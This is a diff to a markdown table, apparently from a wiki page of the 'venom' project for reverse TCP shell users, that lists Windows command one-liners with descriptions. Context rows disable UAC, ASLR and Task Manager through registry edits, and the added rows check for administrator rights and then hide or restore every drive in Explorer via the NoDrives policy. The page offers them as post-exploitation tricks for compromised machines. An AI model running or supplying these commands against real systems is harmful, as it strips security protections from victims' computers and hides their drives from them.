@@ -66,6 +66,12 @@
 |Set-Itemproperty -path 'HKLM:\Software\Microsoft\Windows\CurrentVersion\policies\system' -Name 'EnableLUA' -value 0 -Force|Disable remote UAC|
 |Set-Itemproperty -path 'HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Memory Management' -Name 'MoveImages' -value 0 -Force|Disable ASLR|
 |cmd /R REG ADD HKCU\Software\Microsoft\Windows\CurrentVersion\policies\system /v DisableTaskMgr /t REG_DWORD /d 1 /f|Disable Task Manager|
+|$hidde = (([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($hidde){cmd /R reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer /v NoDrives /t REG_DWORD /d 67108863 /f;cmd /R taskkill /F /IM explorer.exe;start explorer.exe}Else{write-host "   [i] Client Admin Privileges Required (run as administrator)" -ForeGroundColor DarkRed}|Hidde Drives from explorer|
+|$show = (([System.Security.Principal.WindowsIdentity]::GetCurrent()).groups -match "S-1-5-32-544");If($show){Remove-Itemproperty -path 'HKCU:\Software\Microsoft\Windows\CurrentVersion\policies\Explorer' -Name 'NoDrives' -Force;cmd /R taskkill /F /IM explorer.exe;start explorer.exe}Else{write-host "   [i] Client Admin Privileges Required (run as administrator)" -ForeGroundColor DarkRed}|Show Drives on explorer|
+
+
+---
+
 
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
